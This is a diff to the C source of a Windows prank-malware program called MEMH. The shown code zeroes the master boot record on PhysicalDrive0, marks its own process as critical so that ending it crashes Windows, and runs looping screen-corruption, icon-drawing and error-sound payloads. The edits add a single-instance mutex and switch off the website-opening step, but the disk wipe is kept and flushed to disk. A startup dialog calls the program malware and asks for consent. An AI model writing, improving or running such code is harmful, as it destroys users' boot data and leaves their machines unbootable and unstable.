@@ -5,7 +5,10 @@
 
 #pragma comment(lib, "Shell32.lib")
 
-// MinGW-compatible function-pointer definition.
+// false = do not open websites.
+// true  = open every website once, never repeatedly.
+static const bool OPEN_WEBSITES_ONCE = false;
+
 typedef VOID (WINAPI *RtlSetProcessIsCritical)(
 	IN BOOLEAN NewValue,
 	OUT PBOOLEAN OldValue,
@@ -53,31 +56,30 @@ BOOL EnablePriv(LPCSTR lpszPriv)
 
 BOOL ProtectProcess()
 {
-	HMODULE hDLL;
-	RtlSetProcessIsCritical fSetCritical;
+	HMODULE hDLL = LoadLibraryA("ntdll.dll");
 
-	hDLL = LoadLibraryA("ntdll.dll");
-
-	if (hDLL != NULL)
+	if (hDLL == NULL)
 	{
-		EnablePriv(SE_DEBUG_NAME);
+		return FALSE;
+	}
 
-		fSetCritical = (RtlSetProcessIsCritical)GetProcAddress(
+	EnablePriv(SE_DEBUG_NAME);
+
+	RtlSetProcessIsCritical fSetCritical =
+		(RtlSetProcessIsCritical)GetProcAddress(
 			hDLL,
 			"RtlSetProcessIsCritical"
 		);
 
-		if (!fSetCritical)
-		{
-			return FALSE;
-		}
-
-		// Mark this program as a critical Windows process.
-		fSetCritical(1, 0, 0);
-		return TRUE;
+	if (fSetCritical == NULL)
+	{
+		return FALSE;
 	}
 
-	return FALSE;
+	// Ending this process in Task Manager may crash Windows.
+	fSetCritical(1, 0, 0);
+
+	return TRUE;
 }
 
 void OpenNotepadWithMessage()
@@ -142,7 +144,6 @@ void OpenNotepadWithMessage()
 		CloseHandle(file);
 	}
 
-	// Add quotation marks in case the path contains spaces.
 	wsprintfA(parameters, "\"%s\"", filePath);
 
 	ShellExecuteA(
@@ -167,8 +168,18 @@ void OpenWebsite(LPCSTR address)
 	);
 }
 
-void OpenWebsites()
+void OpenWebsitesOnce()
 {
+	// Prevents this function from opening the websites again.
+	static bool websitesAlreadyOpened = false;
+
+	if (websitesAlreadyOpened)
+	{
+		return;
+	}
+
+	websitesAlreadyOpened = true;
+
 	static const char* websites[] =
 	{
 		"https://www.google.com/search?q=rick+astley+is+everywhere",
@@ -192,13 +203,10 @@ void OpenWebsites()
 	for (int i = 0; i < websiteCount; i++)
 	{
 		OpenWebsite(websites[i]);
-
-		// Give the browser time to open each tab.
 		Sleep(350);
 	}
 }
 
-// Plays Windows error, warning, information, and question sounds.
 DWORD WINAPI errorsounds(LPVOID lpstart)
 {
 	static const UINT sounds[] =
@@ -215,21 +223,19 @@ DWORD WINAPI errorsounds(LPVOID lpstart)
 	while (true)
 	{
 		MessageBeep(sounds[rand() % soundCount]);
-
-		// Wait between 350 and 949 milliseconds.
 		Sleep(350 + (rand() % 600));
 	}
 
 	return 0;
 }
 
-// Overwrites the first 512 bytes of PhysicalDrive0.
+// This runs once and overwrites the first 512 bytes of PhysicalDrive0.
 DWORD WINAPI mbr(LPVOID lpstart)
 {
 	char mbrData[512];
 	ZeroMemory(&mbrData, sizeof(mbrData));
 
-	HANDLE MBR = CreateFileW(
+	HANDLE drive = CreateFileW(
 		L"\\\\.\\PhysicalDrive0",
 		GENERIC_ALL,
 		FILE_SHARE_READ | FILE_SHARE_WRITE,
@@ -239,19 +245,20 @@ DWORD WINAPI mbr(LPVOID lpstart)
 		NULL
 	);
 
-	if (MBR != INVALID_HANDLE_VALUE)
+	if (drive != INVALID_HANDLE_VALUE)
 	{
 		DWORD written = 0;
 
 		WriteFile(
-			MBR,
+			drive,
 			mbrData,
 			512,
 			&written,
 			NULL
 		);
 
-		CloseHandle(MBR);
+		FlushFileBuffers(drive);
+		CloseHandle(drive);
 	}
 
 	return 0;
@@ -276,38 +283,38 @@ DWORD WINAPI message(LPVOID lpstart)
 
 DWORD WINAPI colours(LPVOID lpstart)
 {
-	int xs = GetSystemMetrics(SM_CXSCREEN);
-	int ys = GetSystemMetrics(SM_CYSCREEN);
+	int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+	int screenHeight = GetSystemMetrics(SM_CYSCREEN);
 
 	while (true)
 	{
-		HWND upWnd = GetForegroundWindow();
-		HDC upHdc = GetDC(upWnd);
-		HDC desktop = GetDC(NULL);
+		HWND foregroundWindow = GetForegroundWindow();
+		HDC foregroundDC = GetDC(foregroundWindow);
+		HDC desktopDC = GetDC(NULL);
 
-		if (upHdc != NULL && desktop != NULL)
+		if (foregroundDC != NULL && desktopDC != NULL)
 		{
 			BitBlt(
-				desktop,
+				desktopDC,
 				-1,
 				1,
-				xs,
-				ys,
-				upHdc,
+				screenWidth,
+				screenHeight,
+				foregroundDC,
 				2,
 				2,
 				0x999999
 			);
 		}
 
-		if (upHdc != NULL)
+		if (foregroundDC != NULL)
 		{
-			ReleaseDC(upWnd, upHdc);
+			ReleaseDC(foregroundWindow, foregroundDC);
 		}
 
-		if (desktop != NULL)
+		if (desktopDC != NULL)
 		{
-			ReleaseDC(NULL, desktop);
+			ReleaseDC(NULL, desktopDC);
 		}
 
 		Sleep(500);
@@ -320,26 +327,29 @@ DWORD WINAPI glitches(LPVOID lpstart)
 {
 	HDC hdc = GetDC(NULL);
 
-	int x = GetSystemMetrics(SM_CXSCREEN);
-	int y = GetSystemMetrics(SM_CYSCREEN);
+	int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+	int screenHeight = GetSystemMetrics(SM_CYSCREEN);
 
 	while (true)
 	{
-		if (hdc != NULL && x > 400 && y > 400)
+		if (
+			hdc != NULL &&
+			screenWidth > 400 &&
+			screenHeight > 400)
 		{
-			int x1 = rand() % (x - 400);
-			int y1 = rand() % (y - 400);
-			int x2 = rand() % (x - 400);
-			int y2 = rand() % (y - 400);
-			int w = rand() % 400;
-			int h = rand() % 400;
+			int x1 = rand() % (screenWidth - 400);
+			int y1 = rand() % (screenHeight - 400);
+			int x2 = rand() % (screenWidth - 400);
+			int y2 = rand() % (screenHeight - 400);
+			int width = rand() % 400;
+			int height = rand() % 400;
 
 			BitBlt(
 				hdc,
 				x1,
 				y1,
-				w,
-				h,
+				width,
+				height,
 				hdc,
 				x2,
 				y2,
@@ -356,12 +366,14 @@ DWORD WINAPI glitches(LPVOID lpstart)
 DWORD WINAPI tunnel(LPVOID lpstart)
 {
 	HDC hdc = GetDC(NULL);
+	HWND desktopWindow = GetDesktopWindow();
 	RECT rect;
-	HWND hwnd = GetDesktopWindow();
 
 	while (true)
 	{
-		if (hdc != NULL && GetWindowRect(hwnd, &rect))
+		if (
+			hdc != NULL &&
+			GetWindowRect(desktopWindow, &rect))
 		{
 			int width = rect.right - rect.left;
 			int height = rect.bottom - rect.top;
@@ -394,8 +406,8 @@ DWORD WINAPI invers(LPVOID lpstart)
 {
 	HDC hdc = GetDC(NULL);
 
-	int x = GetSystemMetrics(SM_CXSCREEN);
-	int y = GetSystemMetrics(SM_CYSCREEN);
+	int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+	int screenHeight = GetSystemMetrics(SM_CYSCREEN);
 
 	while (true)
 	{
@@ -405,8 +417,8 @@ DWORD WINAPI invers(LPVOID lpstart)
 				hdc,
 				0,
 				0,
-				x,
-				y,
+				screenWidth,
+				screenHeight,
 				hdc,
 				0,
 				0,
@@ -424,17 +436,20 @@ DWORD WINAPI drawwarning(LPVOID lpstart)
 {
 	HDC hdc = GetDC(NULL);
 
-	int x = GetSystemMetrics(SM_CXSCREEN);
-	int y = GetSystemMetrics(SM_CYSCREEN);
+	int screenWidth = GetSystemMetrics(SM_CXSCREEN);
+	int screenHeight = GetSystemMetrics(SM_CYSCREEN);
 
 	while (true)
 	{
-		if (hdc != NULL && x > 0 && y > 0)
+		if (
+			hdc != NULL &&
+			screenWidth > 0 &&
+			screenHeight > 0)
 		{
 			DrawIcon(
 				hdc,
-				rand() % x,
-				rand() % y,
+				rand() % screenWidth,
+				rand() % screenHeight,
 				LoadIcon(NULL, IDI_WARNING)
 			);
 		}
@@ -448,16 +463,18 @@ DWORD WINAPI drawwarning(LPVOID lpstart)
 DWORD WINAPI drawerror(LPVOID lpstart)
 {
 	HDC hdc = GetDC(NULL);
-	POINT pt;
+	POINT cursorPosition;
 
 	while (true)
 	{
-		if (hdc != NULL && GetCursorPos(&pt))
+		if (
+			hdc != NULL &&
+			GetCursorPos(&cursorPosition))
 		{
 			DrawIcon(
 				hdc,
-				pt.x,
-				pt.y,
+				cursorPosition.x,
+				cursorPosition.y,
 				LoadIcon(NULL, IDI_HAND)
 			);
 		}
@@ -476,12 +493,45 @@ int WINAPI WinMain(
 {
 	srand((unsigned int)GetTickCount());
 
+	// Allow only one MEMH process, preventing repeated websites
+	// and repeated MBR writes from multiple copies.
+	HANDLE singleInstance = CreateMutexA(
+		NULL,
+		TRUE,
+		"MEMH_Single_Instance_Mutex"
+	);
+
+	if (singleInstance == NULL)
+	{
+		MessageBoxA(
+			NULL,
+			"Could not create the single-instance mutex.",
+			"MEMH",
+			MB_OK | MB_ICONERROR
+		);
+
+		return 1;
+	}
+
+	if (GetLastError() == ERROR_ALREADY_EXISTS)
+	{
+		MessageBoxA(
+			NULL,
+			"MEMH is already running.\n\n"
+			"No additional websites or MBR writes were started.",
+			"MEMH",
+			MB_OK | MB_ICONINFORMATION
+		);
+
+		CloseHandle(singleInstance);
+		return 0;
+	}
+
 	int answer = MessageBoxA(
 		NULL,
 		"The software you just executed is considered malware.\n\n"
-		"It opens Notepad and several Google searches.\n"
-		"It plays system sounds and displays visual effects.\n"
-		"It also overwrites the MBR on PhysicalDrive0.\n\n"
+		"It opens Notepad and displays visual and sound effects.\n"
+		"It overwrites the MBR on PhysicalDrive0.\n\n"
 		"Back up your data and test it in a virtual machine.\n\n"
 		"Do you want to continue?",
 		"Warning!",
@@ -492,12 +542,14 @@ int WINAPI WinMain(
 	{
 		DWORD introStart = GetTickCount();
 
-		// Intro payloads.
 		OpenNotepadWithMessage();
-		OpenWebsites();
 
-		// Start the main payloads approximately 20 seconds
-		// after the intro began.
+		if (OPEN_WEBSITES_ONCE)
+		{
+			OpenWebsitesOnce();
+		}
+
+		// Keep the original 20-second delay.
 		DWORD elapsed = GetTickCount() - introStart;
 
 		if (elapsed < 20000)
@@ -505,12 +557,12 @@ int WINAPI WinMain(
 			Sleep(20000 - elapsed);
 		}
 
+		// The process will appear as MEMH.exe in Task Manager.
 		ProtectProcess();
 
-		// Start error sounds with the main payloads.
 		CreateThread(NULL, 0, errorsounds, NULL, 0, NULL);
 
-		// Start the MBR payload.
+		// The MBR payload is created only once.
 		CreateThread(NULL, 0, mbr, NULL, 0, NULL);
 		Sleep(30000);
 
@@ -530,7 +582,7 @@ int WINAPI WinMain(
 		CreateThread(NULL, 0, glitches, NULL, 0, NULL);
 		CreateThread(NULL, 0, colours, NULL, 0, NULL);
 
-		// Keep the program and its payload threads running.
+		// Keep MEMH.exe running and visible in Task Manager.
 		Sleep(INFINITE);
 	}
 	else
@@ -543,5 +595,6 @@ int WINAPI WinMain(
 		);
 	}
 
+	CloseHandle(singleInstance);
 	return 0;
 }
